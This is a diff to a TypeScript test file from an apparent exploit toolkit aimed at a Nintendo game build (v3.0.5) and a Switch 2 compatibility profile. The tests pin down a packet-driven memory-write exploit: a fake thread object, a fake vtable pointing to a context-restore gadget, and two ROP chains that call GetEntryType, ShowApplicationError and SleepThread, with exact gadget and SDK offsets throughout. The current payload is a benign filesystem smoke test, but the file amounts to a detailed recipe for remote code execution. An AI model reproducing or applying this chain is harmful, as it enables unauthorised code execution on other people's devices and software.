@@ -9,14 +9,16 @@ import { runExploitAuto, type AutoDeps } from "../../../src/versions/auto.ts";
 import { V304_PROFILE } from "../../../src/versions/v304/profile.ts";
 import {
   V305_BRIDGE_CORE_QWORD,
+  V305_BRIDGE_FS_SMOKE_PATH,
+  V305_BRIDGE_FS_SMOKE_PATH_QWORD,
   V305_BRIDGE_LAYOUT,
+  V305_BRIDGE_LOOP_CONTEXT_OFFSETS,
+  V305_BRIDGE_LOOP_SLEEP_NS,
   V305_BRIDGE_MAIN_OFFSETS,
-  V305_BRIDGE_MARKER_VALUE,
   V305_BRIDGE_OBJECT_OFFSETS,
   V305_BRIDGE_PRIORITY,
   V305_BRIDGE_ROP_OFFSETS,
   V305_BRIDGE_SDK_OFFSETS,
-  V305_BRIDGE_SLEEP_NS,
   V305_BRIDGE_THREAD_NAME_QWORD,
   V305_BRIDGE_THREAD_STACK_SIZE,
   buildV305BridgePlan,
@@ -35,43 +37,61 @@ function writeAt(plan: ReturnType<typeof buildV305BridgePlan>, layoutOffset: num
   return matches[0];
 }
 
-test("v3.0.5 bridge plan stages APP_ERR, fake object/context, vtable, stack meta and worker ROP in scratch", () => {
+test("v3.0.5 milestone-2 plan stages GetEntryType smoke chain, persistent loop context and both ROP programs", () => {
   const text = "Mario Kristmas!";
   const plan = buildV305BridgePlan(text, MAIN_BASE, V305_PROFILE);
   const S = MAIN_BASE + 0x129b000n;
+  const smokeRop = S + BigInt(V305_BRIDGE_LAYOUT.smokeRop);
+  const loopRop = S + BigInt(V305_BRIDGE_LAYOUT.loopRop);
   const appErr = S + BigInt(V305_BRIDGE_LAYOUT.appError);
   const obj = S + BigInt(V305_BRIDGE_LAYOUT.object);
+  const loopCtx = S + BigInt(V305_BRIDGE_LAYOUT.loopContext);
   const vtable = S + BigInt(V305_BRIDGE_LAYOUT.vtable);
   const name = S + BigInt(V305_BRIDGE_LAYOUT.threadName);
   const stackMeta = S + BigInt(V305_BRIDGE_LAYOUT.stackMeta);
-  const marker = S + BigInt(V305_BRIDGE_LAYOUT.marker);
-  const rop = S + BigInt(V305_BRIDGE_LAYOUT.ropStack);
+  const fsPath = S + BigInt(V305_BRIDGE_LAYOUT.fsPath);
+  const fsOut = S + BigInt(V305_BRIDGE_LAYOUT.fsOut);
 
   assert.equal(plan.scratchRelative, 0x129b000n);
   assert.equal(plan.scratchAbs, S);
   assert.equal(plan.sdkBase, NATIVE_SDK_BASE);
+  assert.equal(plan.smokeRopAbs, smokeRop);
+  assert.equal(plan.loopRopAbs, loopRop);
   assert.equal(plan.appErrorAbs, appErr);
   assert.equal(plan.objectAbs, obj);
+  assert.equal(plan.loopContextAbs, loopCtx);
   assert.equal(plan.vtableAbs, vtable);
   assert.equal(plan.threadNameAbs, name);
   assert.equal(plan.stackMetaAbs, stackMeta);
-  assert.equal(plan.markerAbs, marker);
-  assert.equal(plan.ropStackAbs, rop);
+  assert.equal(plan.fsPathAbs, fsPath);
+  assert.equal(plan.fsOutAbs, fsOut);
   assert.equal(plan.threadStackSize, 0x4000);
-  // Data sits at/above the staged ROP stack top so downward callee stack growth cannot reach it.
-  assert.equal(appErr, rop + 0x60n);
-  assert.ok(vtable > obj + 0x210n);
   assert.equal(plan.threadLauncherAbs, MAIN_BASE + 0x573a90n);
-  assert.equal(plan.storeGadgetAbs, MAIN_BASE + 0x73c40n);
   assert.equal(plan.restoreContextAbs, NATIVE_SDK_BASE + 0x39cc5cn);
   assert.equal(plan.callGadgetAbs, NATIVE_SDK_BASE + 0x39a068n);
   assert.equal(plan.parkLoopAbs, NATIVE_SDK_BASE + 0x23794n);
   assert.equal(plan.showApplicationErrorAbs, NATIVE_SDK_BASE + 0x11a770n);
   assert.equal(plan.sleepThreadAbs, NATIVE_SDK_BASE + 0x904f8n);
+  assert.equal(plan.getEntryTypeAbs, NATIVE_SDK_BASE + 0x4ff30n);
 
-  // All staging packets are V3-A clean-write B-1 packets and match their writes.
-  assert.equal(plan.stagingPackets.length, plan.writes.length);
+  // Layout ordering: ROP chains are below all data; data is packed below main+0x129d000.
+  assert.ok(smokeRop < loopRop);
+  assert.ok(loopRop + 0x60n <= appErr);
+  assert.ok(appErr + 0x840n <= obj);
+  assert.ok(obj + 0x210n <= loopCtx);
+  assert.ok(loopCtx + 0x210n <= vtable);
+  assert.ok(vtable + 0x18n <= name);
+  assert.ok(name + 8n <= stackMeta);
+  assert.ok(stackMeta + 0x18n <= fsPath);
+  assert.ok(fsPath + 8n <= fsOut);
+  assert.ok(fsOut + 8n <= S + 0x2000n);
+
+  // Staging packets/writes are unique, aligned, in-window V3-A clean writes.
+  const seen = new Set<number>();
   for (const write of plan.writes) {
+    assert.equal(seen.has(write.layoutOffset), false, `duplicate write layout+0x${write.layoutOffset.toString(16)}`);
+    seen.add(write.layoutOffset);
+    assert.equal(write.layoutOffset & 7, 0);
     assert.ok(write.address >= S && write.address + 8n <= S + 0x2000n);
     assert.equal(write.address, S + BigInt(write.layoutOffset));
     assert.equal(write.mainRelativeOffset, 0x129b000n + BigInt(write.layoutOffset));
@@ -93,42 +113,64 @@ test("v3.0.5 bridge plan stages APP_ERR, fake object/context, vtable, stack meta
     assert.ok(write.layoutOffset < V305_BRIDGE_LAYOUT.object);
   }
 
-  // Fake vtable -> SDK context restore gadget.
+  // Fake vtable -> restore-context.
   assert.equal(writeAt(plan, V305_BRIDGE_LAYOUT.vtable + 0x10).value, NATIVE_SDK_BASE + 0x39cc5cn);
   // Thread name qword contains NUL.
   assert.equal(writeAt(plan, V305_BRIDGE_LAYOUT.threadName).value, V305_BRIDGE_THREAD_NAME_QWORD);
   assert.equal(V305_BRIDGE_THREAD_NAME_QWORD & 0xffn, 0x6dn); // 'm'
   assert.equal((V305_BRIDGE_THREAD_NAME_QWORD >> 56n) & 0xffn, 0x00n);
 
-  // Stack meta reset: both slots zero so main+0x573a90 uses the game allocator path.
+  // Stack meta reset uses the game allocator path for both ThreadType and stack.
   assert.equal(writeAt(plan, V305_BRIDGE_LAYOUT.stackMeta + 0x00).value, 0n);
   assert.equal(writeAt(plan, V305_BRIDGE_LAYOUT.stackMeta + 0x08).value, 0n);
 
-  // Worker ROP chain frames.
-  assert.equal(writeAt(plan, V305_BRIDGE_LAYOUT.ropStack + V305_BRIDGE_ROP_OFFSETS.storeFrameX20).value, NATIVE_SDK_BASE + 0x11a770n);
-  assert.equal(writeAt(plan, V305_BRIDGE_LAYOUT.ropStack + V305_BRIDGE_ROP_OFFSETS.storeFrameX19).value, appErr);
-  assert.equal(writeAt(plan, V305_BRIDGE_LAYOUT.ropStack + V305_BRIDGE_ROP_OFFSETS.storeFrameX30).value, NATIVE_SDK_BASE + 0x39a068n);
-  assert.equal(writeAt(plan, V305_BRIDGE_LAYOUT.ropStack + V305_BRIDGE_ROP_OFFSETS.callFrameX20).value, NATIVE_SDK_BASE + 0x904f8n);
-  assert.equal(writeAt(plan, V305_BRIDGE_LAYOUT.ropStack + V305_BRIDGE_ROP_OFFSETS.callFrameX19).value, V305_BRIDGE_SLEEP_NS);
-  assert.equal(writeAt(plan, V305_BRIDGE_LAYOUT.ropStack + V305_BRIDGE_ROP_OFFSETS.callFrameX30).value, NATIVE_SDK_BASE + 0x39a068n);
-  assert.equal(writeAt(plan, V305_BRIDGE_LAYOUT.ropStack + V305_BRIDGE_ROP_OFFSETS.fallbackX30).value, NATIVE_SDK_BASE + 0x23794n);
+  // Safe FS smoke path and output slot.
+  assert.equal(V305_BRIDGE_FS_SMOKE_PATH, "/");
+  assert.equal(V305_BRIDGE_FS_SMOKE_PATH_QWORD, 0x2fn);
+  assert.equal(writeAt(plan, V305_BRIDGE_LAYOUT.fsPath).value, 0x2fn);
+  assert.equal(writeAt(plan, V305_BRIDGE_LAYOUT.fsOut).value, 0n);
 
-  // Fake object fields required by main+0x573a90 and restore-context.
+  // Smoke ROP: GetEntryType -> ShowApplicationError -> restore loop context.
+  const smokeAt = (offset: number) => V305_BRIDGE_LAYOUT.smokeRop + offset;
+  assert.equal(writeAt(plan, smokeAt(V305_BRIDGE_ROP_OFFSETS.smokeAfterFsX20)).value, NATIVE_SDK_BASE + 0x11a770n);
+  assert.equal(writeAt(plan, smokeAt(V305_BRIDGE_ROP_OFFSETS.smokeAfterFsX19)).value, appErr);
+  assert.equal(writeAt(plan, smokeAt(V305_BRIDGE_ROP_OFFSETS.smokeAfterFsX30)).value, NATIVE_SDK_BASE + 0x39a068n);
+  assert.equal(writeAt(plan, smokeAt(V305_BRIDGE_ROP_OFFSETS.smokeAfterShowX20)).value, NATIVE_SDK_BASE + 0x39cc5cn);
+  assert.equal(writeAt(plan, smokeAt(V305_BRIDGE_ROP_OFFSETS.smokeAfterShowX19)).value, loopCtx);
+  assert.equal(writeAt(plan, smokeAt(V305_BRIDGE_ROP_OFFSETS.smokeAfterShowX30)).value, NATIVE_SDK_BASE + 0x39a068n);
+
+  // Loop ROP: GetEntryType -> SleepThread(10 ms) -> restore loop context.
+  const loopAt = (offset: number) => V305_BRIDGE_LAYOUT.loopRop + offset;
+  assert.equal(writeAt(plan, loopAt(V305_BRIDGE_ROP_OFFSETS.loopAfterFsX20)).value, NATIVE_SDK_BASE + 0x904f8n);
+  assert.equal(writeAt(plan, loopAt(V305_BRIDGE_ROP_OFFSETS.loopAfterFsX19)).value, V305_BRIDGE_LOOP_SLEEP_NS);
+  assert.equal(writeAt(plan, loopAt(V305_BRIDGE_ROP_OFFSETS.loopAfterFsX30)).value, NATIVE_SDK_BASE + 0x39a068n);
+  assert.equal(writeAt(plan, loopAt(V305_BRIDGE_ROP_OFFSETS.loopAfterSleepX20)).value, NATIVE_SDK_BASE + 0x39cc5cn);
+  assert.equal(writeAt(plan, loopAt(V305_BRIDGE_ROP_OFFSETS.loopAfterSleepX19)).value, loopCtx);
+  assert.equal(writeAt(plan, loopAt(V305_BRIDGE_ROP_OFFSETS.loopAfterSleepX30)).value, NATIVE_SDK_BASE + 0x39a068n);
+
+  // Fake thread object / initial context fields required by main+0x573a90 and restore-context.
   const objAt = (offset: number) => V305_BRIDGE_LAYOUT.object + offset;
   assert.equal(writeAt(plan, objAt(V305_BRIDGE_OBJECT_OFFSETS.vtable)).value, vtable);
+  assert.equal(writeAt(plan, objAt(V305_BRIDGE_OBJECT_OFFSETS.x1)).value, fsPath);
   assert.equal(writeAt(plan, objAt(V305_BRIDGE_OBJECT_OFFSETS.threadName)).value, name);
   assert.equal(writeAt(plan, objAt(V305_BRIDGE_OBJECT_OFFSETS.stackMeta)).value, stackMeta);
   assert.equal(writeAt(plan, objAt(V305_BRIDGE_OBJECT_OFFSETS.priority)).value, BigInt(V305_BRIDGE_PRIORITY));
   assert.equal(writeAt(plan, objAt(V305_BRIDGE_OBJECT_OFFSETS.stackSize)).value, BigInt(V305_BRIDGE_THREAD_STACK_SIZE));
-  assert.equal(V305_BRIDGE_THREAD_STACK_SIZE, 0x4000);
   const core = writeAt(plan, objAt(V305_BRIDGE_OBJECT_OFFSETS.coreArg));
   assert.equal(core.value, V305_BRIDGE_CORE_QWORD);
   assert.equal((core.value >> 32n) & 0xffffffffn, 0x80000000n);
-  assert.equal(core.value, 0x8000000000000000n);
-  assert.equal(writeAt(plan, objAt(V305_BRIDGE_OBJECT_OFFSETS.x19)).value, marker);
-  assert.equal(writeAt(plan, objAt(V305_BRIDGE_OBJECT_OFFSETS.x20)).value, V305_BRIDGE_MARKER_VALUE);
-  assert.equal(writeAt(plan, objAt(V305_BRIDGE_OBJECT_OFFSETS.sp)).value, rop);
-  assert.equal(writeAt(plan, objAt(V305_BRIDGE_OBJECT_OFFSETS.pc)).value, MAIN_BASE + 0x73c40n);
+  assert.equal(writeAt(plan, objAt(V305_BRIDGE_OBJECT_OFFSETS.x19)).value, fsOut);
+  assert.equal(writeAt(plan, objAt(V305_BRIDGE_OBJECT_OFFSETS.x20)).value, NATIVE_SDK_BASE + 0x4ff30n);
+  assert.equal(writeAt(plan, objAt(V305_BRIDGE_OBJECT_OFFSETS.sp)).value, smokeRop);
+  assert.equal(writeAt(plan, objAt(V305_BRIDGE_OBJECT_OFFSETS.pc)).value, NATIVE_SDK_BASE + 0x39a068n);
+
+  // Persistent loop context fields.
+  const loopCtxAt = (offset: number) => V305_BRIDGE_LAYOUT.loopContext + offset;
+  assert.equal(writeAt(plan, loopCtxAt(V305_BRIDGE_LOOP_CONTEXT_OFFSETS.x1)).value, fsPath);
+  assert.equal(writeAt(plan, loopCtxAt(V305_BRIDGE_LOOP_CONTEXT_OFFSETS.x19)).value, fsOut);
+  assert.equal(writeAt(plan, loopCtxAt(V305_BRIDGE_LOOP_CONTEXT_OFFSETS.x20)).value, NATIVE_SDK_BASE + 0x4ff30n);
+  assert.equal(writeAt(plan, loopCtxAt(V305_BRIDGE_LOOP_CONTEXT_OFFSETS.sp)).value, loopRop);
+  assert.equal(writeAt(plan, loopCtxAt(V305_BRIDGE_LOOP_CONTEXT_OFFSETS.pc)).value, NATIVE_SDK_BASE + 0x39a068n);
 
   // Final V3-B packet calls main+0x573a90(objectAbs) and returns via popG2.
   assert.equal(plan.totalPackets, plan.writes.length + 1);
@@ -145,12 +187,12 @@ test("v3.0.5 bridge plan stages APP_ERR, fake object/context, vtable, stack meta
   assert.equal(lastPayload.readBigUInt64LE(0x360), NATIVE_SDK_BASE + 0x39a068n);
   assert.equal(lastPayload.readBigUInt64LE(0x368 + 0x18), MAIN_BASE + 0x10ccn);
 
-  // Final launch packet address is the thread launcher offset constant.
   assert.equal(V305_BRIDGE_MAIN_OFFSETS.threadLauncher, 0x573a90);
   assert.equal(V305_BRIDGE_SDK_OFFSETS.restoreContext, 0x39cc5c);
+  assert.equal(V305_BRIDGE_SDK_OFFSETS.getEntryType, 0x4ff30);
 });
 
-test("v3.0.5 bridge plan uses runtime Switch 2 compat SDK base automatically", () => {
+test("v3.0.5 milestone-2 plan uses runtime Switch 2 compat SDK base automatically", () => {
   const compatMainBase = 0x8505000n; // low16 == 0x5000 triggers Switch 2 BC runtime profile
   const runtimeProfile = resolveRuntimeProfile(V305_PROFILE, compatMainBase);
   assert.notEqual(runtimeProfile, V305_PROFILE);
@@ -163,9 +205,13 @@ test("v3.0.5 bridge plan uses runtime Switch 2 compat SDK base automatically", (
   assert.equal(plan.callGadgetAbs, compatSdkBase + 0x39a068n);
   assert.equal(plan.showApplicationErrorAbs, compatSdkBase + 0x11a770n);
   assert.equal(plan.sleepThreadAbs, compatSdkBase + 0x904f8n);
+  assert.equal(plan.getEntryTypeAbs, compatSdkBase + 0x4ff30n);
   assert.equal(plan.parkLoopAbs, compatSdkBase + 0x23794n);
   assert.equal(plan.threadLaunchResult.call3Gadget, compatSdkBase + 0x39a068n);
   assert.equal(plan.threadLaunchResult.popG2, compatMainBase + 0x10ccn);
+  // main-relative launcher/scratch do not depend on the SDK delta.
+  assert.equal(plan.threadLauncherAbs, compatMainBase + 0x573a90n);
+  assert.equal(plan.objectAbs, compatMainBase + 0x129b000n + BigInt(V305_BRIDGE_LAYOUT.object));
 });
 
 test("v3.0.5 bridge builder fails closed on wrong profiles, oversized text and misaligned mainBase", () => {
@@ -241,9 +287,12 @@ test("sendV305ThreadBridgePackets sends one 100 ms-gapped V3-A packet per qword 
   assert.equal(summary.scratchRelative, 0x129b000n);
   assert.equal(summary.callResult.callTarget, MAIN_BASE + 0x573a90n);
   assert.equal(summary.objectAbs, plan.objectAbs);
-  assert.equal(summary.markerAbs, plan.markerAbs);
-  assert.equal(summary.markerValue, V305_BRIDGE_MARKER_VALUE);
-  assert.equal(summary.ropStackAbs, plan.ropStackAbs);
+  assert.equal(summary.loopContextAbs, plan.loopContextAbs);
+  assert.equal(summary.fsPathAbs, plan.fsPathAbs);
+  assert.equal(summary.fsOutAbs, plan.fsOutAbs);
+  assert.equal(summary.smokeRopAbs, plan.smokeRopAbs);
+  assert.equal(summary.loopRopAbs, plan.loopRopAbs);
+  assert.equal(summary.getEntryTypeAbs, plan.getEntryTypeAbs);
   assert.deepEqual(
     summary.stores.map((store) => store.offset),
     plan.writes.map((write) => write.layoutOffset)
